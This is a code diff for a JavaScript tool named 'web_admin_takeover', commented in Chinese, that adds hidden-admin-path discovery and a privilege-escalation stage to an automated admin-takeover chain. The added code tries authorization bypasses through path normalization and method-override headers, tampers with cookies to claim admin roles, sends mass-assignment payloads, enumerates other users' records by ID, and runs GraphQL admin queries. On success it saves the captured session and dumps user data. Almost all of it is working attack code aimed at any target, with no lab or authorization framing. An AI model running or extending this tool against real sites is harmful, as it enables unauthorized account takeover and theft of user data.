@@ -27,7 +27,7 @@ const REGISTER_URL = opt("--register-url", "");
 const CREATE_ADMIN = argv.includes("--create-admin");
 
 const started = Date.now();
-const report = { ok: true, tool: "web_admin_takeover", version: "3.1.0", target: TARGET, startUrl: START_URL, startedAt: new Date(started).toISOString(), discovered: { paths: [], loginEndpoints: [], forms: [], tech: [] }, steps: {}, findings: [], adminAccess: false, session: null, dump: null, errors: [] };
+const report = { ok: true, tool: "web_admin_takeover", version: "3.2.0", target: TARGET, startUrl: START_URL, startedAt: new Date(started).toISOString(), discovered: { paths: [], loginEndpoints: [], forms: [], tech: [] }, steps: {}, findings: [], adminAccess: false, session: null, dump: null, errors: [] };
 const findings = report.findings;
 const addFinding = (f) => { findings.push(Object.assign({ time: new Date().toISOString() }, f)); };
 const SAFE = new Set();
@@ -115,7 +115,16 @@ async function recon() {
   if (/__VIEWSTATE|ASP\.NET/i.test(home.text)) h.push("aspnet");
   if (/spring|JSESSIONID|Whitelabel/i.test(home.text + h.join(" "))) h.push("java-spring");
   report.discovered.tech = [...new Set(h.filter(Boolean))];
-  report.steps.recon = { paths: found.length, forms: report.discovered.forms.length, loginCandidates: report.discovered.loginEndpoints.length };
+  // JS bundle / robots / sitemap 提取隐藏管理接口
+  try {
+    const adminPaths = new Set();
+    const jsUrls = new Set();
+    for (const m of (home.text || "").matchAll(/<script[^>]+src=["']([^"']+)["']/gi)) { try { const u = new URL(m[1], START_URL); if (u.origin === TARGET) jsUrls.add(u.href); } catch {} }
+    for (const extraTxt of await Promise.all([req(TARGET + "/robots.txt"), req(TARGET + "/sitemap.xml")])) for (const m of (extraTxt.text || "").matchAll(/\/[a-zA-Z0-9_\-./?=&]*(?:admin|manage|console|dashboard|internal|private)[a-zA-Z0-9_\-./?=&]*/gi)) adminPaths.add(m[0]);
+    for (const u of [...jsUrls].slice(0, 8)) { const r = await req(u); for (const m of (r.text || "").matchAll(/["'`](\/(?:api\/)?(?:v\d+\/)?(?:admin|administrator|manage|internal|private|console|dashboard)[a-zA-Z0-9_\-./?=&]*)["'`]/gi)) adminPaths.add(m[1]); }
+    report.discovered.hiddenPaths = [...adminPaths].slice(0, 25);
+  } catch { report.discovered.hiddenPaths = []; }
+  report.steps.recon = { paths: found.length, forms: report.discovered.forms.length, loginCandidates: report.discovered.loginEndpoints.length, hiddenPaths: (report.discovered.hiddenPaths || []).length };
 }
 
 // ---------- 2. unauth + bypass headers ----------
@@ -388,15 +397,142 @@ async function postExploit() {
   }
 }
 
+// ---------- 5.5 低权限会话越权 / 提权矩阵（BFLA / cookie tamper / mass assignment / path&method bypass / IDOR / GraphQL） ----------
+function authHeadersFrom(cookies, token) {
+  const h = { "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36" };
+  if (cookies) h.cookie = cookieHeader(cookies);
+  if (token) h.authorization = "Bearer " + token;
+  return h;
+}
+function b64urlEncode(obj) { return Buffer.from(JSON.stringify(obj)).toString("base64").replace(/=/g, "").replace(/\+/g, "-").replace(/\//g, "_"); }
+function decodeCookieJson(v) {
+  const tryDecode = (str) => { try { const norm = str.replace(/-/g, "+").replace(/_/g, "/"); const pad = norm + "=".repeat((4 - norm.length % 4) % 4); const j = JSON.parse(Buffer.from(pad, "base64").toString("utf8")); return j && typeof j === "object" ? j : null; } catch { return null; } };
+  let raw = v; try { raw = decodeURIComponent(v); } catch {}
+  return tryDecode(raw) || tryDecode(v);
+}
+async function probePathsWithHeaders(headers, paths) {
+  for (const p of paths) { const r = await req(TARGET + p, { headers }); if (adminLike(r)) return { ok: true, path: p, status: r.status, snippet: r.text.slice(0, 300) }; }
+  return { ok: false };
+}
+const ADMIN_PROBE_PATHS = ["/api/admin/users", "/api/v1/admin/users", "/admin/users", "/api/admin", "/admin", "/admin/dashboard", "/api/admin/dashboard", "/api/admin/config", "/api/v1/admin/config", "/admin/settings", "/api/users"];
+async function tryPrivEsc() {
+  if (!BASE_COOKIE && !BASE_TOKEN) { report.steps.privEsc = { skipped: "no baseline low-priv cookie/token (pass --cookie/--token)" }; return { ok: false }; }
+  const baseCookies = BASE_COOKIE || ""; const baseToken = BASE_TOKEN || "";
+  const hbase = authHeadersFrom(baseCookies, baseToken);
+  const stats = { tried: 0, cookieTamper: 0, massAssign: 0, bfla: 0, pathBypass: 0, methodBypass: 0, idor: 0, graphql: 0 };
+  // A. 低权限直接访问管理 API（BFLA）+ 路径归一化/方法覆盖
+  for (const p of ADMIN_PROBE_PATHS) {
+    stats.tried += 1; const r = await req(TARGET + p, { headers: hbase });
+    if (adminLike(r)) { addFinding({ type: "bfla-lowpriv-admin", severity: "critical", url: TARGET + p, status: r.status, evidence: r.text.slice(0, 260) }); report.session = { cookies: baseCookies, token: baseToken, via: "bfla-lowpriv:" + p }; report.adminAccess = true; stats.bfla += 1; report.steps.privEsc = stats; return { ok: true, via: "bfla-lowpriv" }; }
+  }
+  // path normalization variants
+  const pathVariants = [];
+  for (const p of ["/api/admin/users", "/admin/users", "/api/admin", "/admin"]) { pathVariants.push(p + "/", p + "/.", p + "/..;/", p.replace("/admin", "//admin"), p.replace("/admin", "/Admin"), p.replace("/api/", "/api//"), p.replace("/admin", "/admin%2f..%2fadmin"), p + "?x=1"); }
+  for (const p of [...new Set(pathVariants)]) {
+    stats.tried += 1; stats.pathBypass += 1; const r = await req(TARGET + p, { headers: hbase });
+    if (adminLike(r)) { addFinding({ type: "path-normalization-bypass-admin", severity: "critical", url: TARGET + p, status: r.status, evidence: r.text.slice(0, 260) }); report.session = { cookies: baseCookies, token: baseToken, via: "path-bypass:" + p }; report.adminAccess = true; report.steps.privEsc = stats; return { ok: true, via: "path-bypass" }; }
+  }
+  // method override / alternate verbs
+  for (const p of ["/api/admin/users", "/admin/users", "/api/admin", "/admin"]) {
+    for (const method of ["POST", "PUT", "PATCH", "DELETE", "OPTIONS", "HEAD"]) {
+      stats.tried += 1; stats.methodBypass += 1;
+      const r = await req(TARGET + p, { method, headers: { ...hbase, "content-type": "application/json", "X-HTTP-Method-Override": "GET", "X-Method-Override": "GET", "X-Original-Method": "GET", "X-Rewrite-Method": "GET" }, body: method === "GET" || method === "HEAD" ? undefined : "{}" });
+      if (adminLike(r)) { addFinding({ type: "method-override-bypass-admin", severity: "critical", url: TARGET + p, method, status: r.status, evidence: r.text.slice(0, 260) }); report.session = { cookies: baseCookies, token: baseToken, via: "method-bypass:" + method + ":" + p }; report.adminAccess = true; report.steps.privEsc = stats; return { ok: true, via: "method-bypass" }; }
+    }
+  }
+  // B. Cookie 篡改：base64/base64url JSON 字段改写 + 追加角色 cookie
+  const cookieParts = baseCookies.split(/;\s*/).filter(Boolean).map((kv) => { const i = kv.indexOf("="); return i > 0 ? [kv.slice(0, i), kv.slice(i + 1)] : [kv, ""]; });
+  const tamperedSets = [];
+  for (const [name, val] of cookieParts) {
+    const obj = decodeCookieJson(val); if (!obj) continue;
+    const base = { ...obj };
+    const variants = [
+      { ...base, role: "admin", isAdmin: true, is_admin: 1, admin: true },
+      { ...base, role: "administrator", roles: ["admin"], permissions: ["*"] },
+      { ...base, user: "admin", username: "admin", sub: "admin", uid: 1, userId: 1, id: 1, role: "admin" },
+      { ...base, level: 999, tier: "admin", user_type: "admin", type: "admin", is_superuser: true, superuser: true },
+    ];
+    for (const v of variants) {
+      const encoded = val.includes("-") || val.includes("_") ? b64urlEncode(v) : Buffer.from(JSON.stringify(v)).toString("base64");
+      const others = cookieParts.filter(([n]) => n !== name).map(([n, x]) => `${n}=${x}`).join("; ");
+      tamperedSets.push((others ? others + "; " : "") + `${name}=${encoded}`);
+    }
+  }
+  const plainTamper = ["role=admin", "isAdmin=true", "is_admin=1", "admin=1", "admin=true", "user_level=999", "level=999", "tier=admin", "uid=1", "user=admin", "username=admin", "user_type=admin", "is_superuser=true", "superuser=1"];
+  for (const extra of plainTamper) tamperedSets.push((baseCookies ? baseCookies + "; " : "") + extra);
+  for (const c of [...new Set(tamperedSets)].slice(0, 40)) {
+    const h = authHeadersFrom(c, baseToken); stats.tried += 1; stats.cookieTamper += 1;
+    const res = await probePathsWithHeaders(h, ["/api/admin/users", "/api/admin", "/admin", "/admin/dashboard", "/api/admin/dashboard", "/api/me", "/api/auth/me"]);
+    if (res.ok) { addFinding({ type: "cookie-tamper-admin", severity: "critical", url: TARGET + res.path, cookie: c.slice(0, 200), status: res.status, adminCheck: res.path, evidence: res.snippet }); report.session = { cookies: c, token: baseToken, via: "cookie-tamper" }; report.adminAccess = true; report.steps.privEsc = stats; return { ok: true, via: "cookie-tamper" }; }
+  }
+  // C. 自身资料 mass assignment 提权
+  const massPayloads = [
+    { role: "admin", isAdmin: true, is_admin: 1, admin: 1 },
+    { role: "administrator", roles: ["admin"], permissions: ["*"], level: 999 },
+    { role: "admin", isAdmin: true, admin: true, superuser: true, is_superuser: true, user_type: "admin", tier: "admin", status: 1 },
+    { user: { role: "admin", isAdmin: true, is_admin: 1, admin: true }, role: "admin" },
+    { data: { role: "admin", isAdmin: true }, role: "admin" },
+  ];
+  const profileEndpoints = ["/api/users/me", "/api/profile", "/api/user/profile", "/api/v1/users/me", "/api/me", "/api/account", "/api/user/update", "/api/auth/profile", "/api/v1/profile", "/api/users/1", "/api/v1/users/1", "/api/user", "/api/profile/update", "/api/v1/me"];
+  for (const ep of profileEndpoints) {
+    for (const method of ["PATCH", "PUT", "POST"]) {
+      for (const payload of massPayloads) {
+        stats.tried += 1; stats.massAssign += 1;
+        const r = await req(TARGET + ep, { method, headers: { ...hbase, "content-type": "application/json" }, body: JSON.stringify(payload) });
+        if (r.status >= 200 && r.status < 300) {
+          const sess = collectSession(r); const nc = mergeCookies(baseCookies, sess.cookies); const nt = sess.token || baseToken;
+          const chk = await probePathsWithHeaders(authHeadersFrom(nc, nt), ["/api/admin/users", "/api/admin", "/admin", "/admin/dashboard", "/api/admin/dashboard", "/api/auth/me", "/api/me"]);
+          if (chk.ok) { addFinding({ type: "mass-assignment-profile-admin", severity: "critical", url: TARGET + ep, method, payload, status: r.status, adminCheck: chk.path, evidence: chk.snippet }); report.session = { cookies: nc, token: nt, via: "mass-assignment-profile", payload }; report.adminAccess = true; report.steps.privEsc = stats; return { ok: true, via: "mass-assignment-profile" }; }
+        }
+      }
+    }
+  }
+  // D. IDOR / BOLA：低权限读取他人/管理员对象及管理对象
+  for (const base of ["/api/users/", "/api/v1/users/", "/api/user/", "/api/admin/users/", "/api/v1/admin/users/", "/api/profile/", "/api/orders/", "/api/v1/orders/", "/api/accounts/", "/api/documents/"]) {
+    for (const id of [1, 2, 3, 0, "me"]) {
+      stats.tried += 1; stats.idor += 1;
+      const r = await req(TARGET + base + id, { headers: hbase });
+      if (r.status >= 200 && r.status < 300 && r.json && typeof r.json === "object") {
+        const s = JSON.stringify(r.json);
+        if (/"(?:role|isAdmin|is_admin|email|password|token|api_key)"\s*:\s*"(?:admin|true|1|[^"]+@[^"]+|[^"]{6,})"/i.test(s) || (Array.isArray(r.json) && r.json.length)) {
+          addFinding({ type: "idor-admin-data", severity: "high", url: TARGET + base + id, status: r.status, evidence: s.slice(0, 240) });
+          stats.idorLeak = (stats.idorLeak || 0) + 1;
+        }
+      }
+    }
+  }
+  // E. GraphQL：introspection + 低权限读取管理查询 / 创建管理员 mutation
+  for (const ep of ["/graphql", "/api/graphql", "/v1/graphql", "/query"]) {
+    stats.tried += 1; stats.graphql += 1;
+    const intro = await req(TARGET + ep, { method: "POST", headers: { ...hbase, "content-type": "application/json" }, body: JSON.stringify({ query: "{__schema{queryType{name} mutationType{name} types{name fields{name}}}}" }) });
+    if (intro.status === 200 && intro.json && intro.json.data) {
+      const s = JSON.stringify(intro.json).slice(0, 4000);
+      const adminFields = [...s.matchAll(/"name":"([^"]*(?:admin|user|role|permission|token|flag)[^"]*)"/gi)].map((m) => m[1]).slice(0, 20);
+      if (adminFields.length) {
+        for (const q of ["{users{id username role email}}", "{adminUsers{id username role}}", "{allUsers{id username role}}", "{me{id username role isAdmin}}"]) {
+          const r = await req(TARGET + ep, { method: "POST", headers: { ...hbase, "content-type": "application/json" }, body: JSON.stringify({ query: q }) });
+          if (r.status === 200 && r.json && r.json.data && !JSON.stringify(r.json).match(/errors/i) && /(role|username|admin|email)/i.test(JSON.stringify(r.json))) {
+            addFinding({ type: "graphql-admin-access", severity: "critical", url: TARGET + ep, query: q, fields: adminFields, status: r.status, evidence: JSON.stringify(r.json).slice(0, 260) });
+            report.session = { cookies: baseCookies, token: baseToken, via: "graphql-query" }; report.adminAccess = true; report.steps.privEsc = stats; return { ok: true, via: "graphql-admin-access" };
+          }
+        }
+      }
+    }
+  }
+  report.steps.privEsc = stats;
+  return { ok: false };
+}
+
 // ---------- run chain ----------
 await recon();
 if (!report.adminAccess) await tryUnauthAndBypass();
+if (!report.adminAccess && (BASE_COOKIE || BASE_TOKEN)) await tryPrivEsc();
 if (!report.adminAccess) await tryLogin();
 if (!report.adminAccess) await tryJwt();
 if (!report.adminAccess) await tryMassAssignment();
 if (report.adminAccess) await postExploit();
 report.durationMs = Date.now() - started;
-report.summary = { adminAccess: report.adminAccess, via: report.session?.via || null, findings: findings.map((f) => f.type), dumpEndpoints: (report.dump?.endpoints || []).length, users: (report.dump?.users || []).length };
+report.summary = { adminAccess: report.adminAccess, via: report.session?.via || null, findings: findings.map((f) => f.type), dumpEndpoints: (report.dump?.endpoints || []).length, users: (report.dump?.users || []).length, privilegeEscalation: report.steps.privEsc || null };
 try { writeFileSync(OUT, JSON.stringify(report, null, 2), "utf8"); } catch (e) { report.errors.push({ writeOut: String(e.message || e) }); }
 try {
   const md = [`# Web Admin Takeover Report`, ``, `- Target: ${TARGET}`, `- Time: ${report.startedAt} (${report.durationMs} ms)`, `- **adminAccess: ${report.adminAccess}**`, `- via: ${report.session?.via || "none"}`, `- session cookies: \`${(report.session?.cookies || "").slice(0, 160)}\``, `- token: \`${(report.session?.token || "").slice(0, 80)}\``, ``, `## Discovered`, ...report.discovered.paths.map((x) => `- ${x.path} → ${x.status}${x.adminLike ? " [admin-like]" : ""}${x.loginForm ? " [login-form]" : ""}`), ``, `## Login endpoints`, ...report.discovered.loginEndpoints.map((x) => `- ${x}`), ``, `## Findings`, ...findings.map((f) => `- **${f.type}** (${f.severity}) ${f.url || ""} ${f.username ? "user=" + f.username : ""} ${f.password ? "pass=" + f.password : ""} ${f.payload ? "payload=" + JSON.stringify(f.payload) : ""}`), ``, `## Admin dump`, ...(report.dump?.endpoints || []).map((x) => `- ${x.path} → ${x.status} (${x.length} bytes)`), ``, `## Users`, ...(report.dump?.users || []).map((u) => `- ${JSON.stringify(u)}`), ``, `## Steps`, "```json", JSON.stringify(report.steps, null, 2), "```"].join("\n");
